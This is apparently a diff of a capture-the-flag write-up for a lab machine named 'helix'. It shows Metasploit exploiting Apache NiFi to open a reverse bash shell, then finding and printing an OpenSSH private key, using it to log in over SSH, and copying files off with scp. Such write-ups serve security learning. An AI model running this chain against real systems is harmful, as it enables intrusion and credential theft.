@@ -108,15 +108,285 @@ msf > use exploit/multi/http/apache_nifi_processor_rce
 [*] Using configured payload cmd/unix/reverse_bash
 msf exploit(multi/http/apache_nifi_processor_rce) > set LHOST tun0
 LHOST => 10.10.15.136
+msf exploit(multi/http/apache_nifi_processor_rce) > set RHOSTS flow.helix.htb
+RHOSTS => flow.helix.htb
+msf exploit(multi/http/apache_nifi_processor_rce) > set TARGETURI /
+TARGETURI => /
 msf exploit(multi/http/apache_nifi_processor_rce) > set RPORT 80
 RPORT => 80
 msf exploit(multi/http/apache_nifi_processor_rce) > set VHOST flow.helix.htb
 VHOST => flow.helix.htb
-msf exploit(multi/http/apache_nifi_processor_rce) > set RHOSTS flow.helix.htb
-RHOSTS => flow.helix.htb
+msf exploit(multi/http/apache_nifi_processor_rce) > show options
+
+Module options (exploit/multi/http/apache_nifi_processor_rce):
+
+   Name          Current Setting  Required  Description
+   ----          ---------------  --------  -----------
+   BEARER-TOKEN                   no        JWT authenticate with
+   DELAY         5                yes       The delay (s) before stopping and deleting the processor
+   PASSWORD                       no        Password to authenticate with
+   Proxies                        no        A proxy chain of format type:host:port[,type:host:port][...]. Supporte
+                                            d proxies: sapni, socks4, socks5, socks5h, http
+   RHOSTS        flow.helix.htb   yes       The target host(s), see https://docs.metasploit.com/docs/using-metaspl
+                                            oit/basics/using-metasploit.html
+   RPORT         80               yes       The target port (TCP)
+   TARGETURI     /                yes       The base path
+   USERNAME                       no        Username to authenticate with
+   VHOST         flow.helix.htb   no        HTTP server virtual host
+
+
+Payload options (cmd/unix/reverse_bash):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  10.10.15.136     yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   Unix (In-Memory)
+
+
+
+View the full module info with the info, or info -d command.
+
+msf exploit(multi/http/apache_nifi_processor_rce) > run
+[-] Msf::OptionValidateError The following options failed to validate:
+[-] Invalid option RHOSTS: Host resolution failed: flow.helix.htb
 msf exploit(multi/http/apache_nifi_processor_rce) > set SSL false
 [!] Changing the SSL option's value may require changing RPORT!
 SSL => false
-msf exploit(multi/http/apache_nifi_processor_rce) > 
+msf exploit(multi/http/apache_nifi_processor_rce) > run
+[-] Msf::OptionValidateError The following options failed to validate:
+[-] Invalid option RHOSTS: Host resolution failed: flow.helix.htb
+msf exploit(multi/http/apache_nifi_processor_rce) > set RHOST 10.129.245.123
+RHOST => 10.129.245.123
+msf exploit(multi/http/apache_nifi_processor_rce) > run
+[*] Started reverse TCP handler on 10.10.15.136:4444 
+[*] Running automatic check ("set AutoCheck false" to disable)
+[!] The service is running, but could not be validated. Apache NiFi instance does not support logins
+[*] Command shell session 1 opened (10.10.15.136:4444 -> 10.129.245.123:45570) at 2026-08-15 14:42:06 -0400
+[*] Waiting 5 seconds before stopping and deleting
+[+] Processor Stop sent successfully
+[+] Processor Delete sent successfully
+
+ls
+bin
+conf
+content_repository
+database_repository
+docs
+extensions
+flowfile_repository
+lib
+LICENSE
+logs
+nifi-1.21.0
+NOTICE
+provenance_repository
+README
+run
+state
+support-bundles
+work
+pwd
+/opt/nifi-1.21.0
+use 1
+sh: 5: use: not found
+whoami
+nifi
+sessions -i 1
+[*] Wrong number of arguments expected: 1, received: 2
+Usage: sessions <id>
+
+Interact with a different session Id.
+This command only accepts one positive numeric argument.
+This works the same as calling this from the MSF shell: sessions -i <session id>
+
+id
+uid=998(nifi) gid=998(nifi) groups=998(nifi)
+
 
 ```
+
+
+
+
+
+we try to find every file in the shell
+
+```
+find . -type f -exec file {} \; > /dev/shm/files.lst
+```
+
+```
+head /dev/shm/files.lst
+```
+
+```
+awk -F: '{print $2}' /dev/shm/files.lst |sort | uniq -c |sort -nr
+```
+
+The above command shows unique things
+
+```
+awk -F: '{print $2}' /dev/shm/files.lst | awk '{print $1, $2, $3}' |sort | uniq -c |sort -nr
+```
+
+```apl
+awk -F: '{print $2}' /dev/shm/files.lst | awk '{print $1, $2, $3}' |sort | uniq -c |sort -nr
+   2365 Zip archive data,
+    976 Java archive data
+    878 HTML document, ASCII
+    678 ASCII text 
+    453 compiled Java class
+    395 ASCII text, with
+    376 PNG image data,
+    146 data  
+    115 XML 1.0 document,
+     94 Java source, ASCII
+     45 exported SGML document,
+     33 Unicode text, UTF-8
+     19 gzip compressed data,
+     19 empty  
+     14 HTML document, Unicode
+     10 TrueType Font data,
+     10 JSON data 
+      9 GIF image data,
+      6 DOS batch file,
+      6 CSV text 
+      5 SVG Scalable Vector
+      4 Web Open Font
+      3 MS Windows icon
+      2 OpenPGP Secret Key
+      2 OpenPGP Public Key
+      2 Embedded OpenType (EOT),
+      2 C++ source, ASCII
+      2 C source, ASCII
+      1 troff or preprocessor
+      1 POSIX shell script,
+      1 OpenType font data
+      1 OpenSSH private key
+      1 Non-ISO extended-ASCII text,
+      1 Nim source code,
+      1 a /usr/bin/env sh
+      1 assembler source, ASCII
+      1 Algol 68 source,
+
+
+```
+
+We notice an ssh key
+
+```
+grep OpenSSH /dev/shm/files.lst
+```
+
+```
+grep OpenSSH /dev/shm/files.lst
+./support-bundles/operator_id_ed25519.bak: OpenSSH private key
+
+```
+
+We cat the key&#x20;
+
+```
+cat ./support-bundles/operator_id_ed25519.bak
+-----BEGIN OPENSSH PRIVATE KEY-----
+b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtzc2gtZW
+QyNTUxOQAAACDouEevtXQL5puMEPQzMGEo/LSrbETsWVDH8B41VHNbOwAAAJhCUmdYQlJn
+WAAAAAtzc2gtZWQyNTUxOQAAACDouEevtXQL5puMEPQzMGEo/LSrbETsWVDH8B41VHNbOw
+AAAEBWd4qZPQ48ePEdHec/Fquwu8Apm+TkeJJTwODupeRtwui4R6+1dAvmm4wQ9DMwYSj8
+tKtsROxZUMfwHjVUc1s7AAAAD3Jvb3RAbWFuYWdlbWVudAECAwQFBg==
+-----END OPENSSH PRIVATE KEY-----
+
+```
+
+We copy the key and save it to our host machine
+
+T see where the ey comes form, we use the command and we can see `root@management`
+
+```
+cat operator.key| grep -v '^-' |base64 -d | xxd
+```
+
+```
+cat operator.key| grep -v '^-' |base64 -d | xxd
+00000000: 6f70 656e 7373 682d 6b65 792d 7631 0000  openssh-key-v1..
+00000010: 0000 046e 6f6e 6500 0000 046e 6f6e 6500  ...none....none.
+00000020: 0000 0000 0000 0100 0000 3300 0000 0b73  ..........3....s
+00000030: 7368 2d65 6432 3535 3139 0000 0020 e8b8  sh-ed25519... ..
+00000040: 47af b574 0be6 9b8c 10f4 3330 6128 fcb4  G..t......30a(..
+00000050: ab6c 44ec 5950 c7f0 1e35 5473 5b3b 0000  .lD.YP...5Ts[;..
+00000060: 0098 4252 6758 4252 6758 0000 000b 7373  ..BRgXBRgX....ss
+00000070: 682d 6564 3235 3531 3900 0000 20e8 b847  h-ed25519... ..G
+00000080: afb5 740b e69b 8c10 f433 3061 28fc b4ab  ..t......30a(...
+00000090: 6c44 ec59 50c7 f01e 3554 735b 3b00 0000  lD.YP...5Ts[;...
+000000a0: 4056 778a 993d 0e3c 78f1 1d1d e73f 16ab  @Vw..=.<x....?..
+000000b0: b0bb c029 9be4 e478 9253 c0e0 eea5 e46d  ...)...x.S.....m
+000000c0: c2e8 b847 afb5 740b e69b 8c10 f433 3061  ...G..t......30a
+000000d0: 28fc b4ab 6c44 ec59 50c7 f01e 3554 735b  (...lD.YP...5Ts[
+000000e0: 3b00 0000 0f72 6f6f 7440 6d61 6e61 6765  ;....root@manage
+000000f0: 6d65 6e74 0102 0304 0506                 ment......
+                                                                
+```
+
+We add execution permission to the file&#x20;
+
+```
+chmod 600 operator.key
+```
+
+And ssh in as operator
+
+```js
+ssh -i operator.key operator@helix.htb
+The authenticity of host 'helix.htb (10.129.245.123)' can't be established.
+ED25519 key fingerprint is: SHA256:nGwNnXA5oCIEMCxZ3joJWy3usUFUt70Wqy72RayvMNA
+<--snip-->
+operator@helix:~$ 
+```
+
+And we get the user flag
+
+```cjs
+operator@helix:~$ pwd
+/home/operator
+operator@helix:~$ ls -la
+total 968
+drwxr-x--- 5 operator operator   4096 May  5 10:18  .
+drwxr-xr-x 3 root     root       4096 May  5 10:18  ..
+lrwxrwxrwx 1 root     root          9 Apr 20 10:14  .bash_history -> /dev/null
+-rw-r--r-- 1 operator operator    220 Jan  6  2022  .bash_logout
+-rw-r--r-- 1 operator operator   3771 Jan  6  2022  .bashrc
+drwx------ 3 operator operator   4096 May  5 10:18  .cache
+-rw------- 1 operator operator 920611 Jan 26  2026 'control systems diagram.png'
+drwxrwxr-x 5 operator operator   4096 May  5 10:18  .local
+lrwxrwxrwx 1 root     root          9 Jan 26  2026  .mysql_history -> /dev/null
+-rw-rw-r-- 1 operator operator  28453 Apr 16 08:50 'Operator Control & Safety Guide.pdf'
+-rw-r--r-- 1 operator operator    807 Jan  6  2022  .profile
+drwx------ 2 operator operator   4096 May  5 10:18  .ssh
+-rw-r----- 1 root     operator     33 Aug 15 18:17  user.txt
+lrwxrwxrwx 1 root     root          9 Jan 26  2026  .viminfo -> /dev/null
+
+```
+
+We also have two files int he diirectory, a pdf and  a png file. We'll go ahead and save them to our local direcory and view them
+
+```
+scp -i operator.key operator@helix.htb:*.* .
+```
+
+```
+scp -i operator.key operator@helix.htb:*.* .
+Operator Control & Safety Guide.pdf                                                                                                                                                                       100%   28KB  27.7KB/s   00:01    
+control systems diagram.png                                                                                                                                                                               100%  899KB  78.6KB/s   00:11    
+user.txt             
+```
+
+When we open the png file
+
+<figure><img src="../.gitbook/assets/image (12).png" alt=""><figcaption></figcaption></figure>
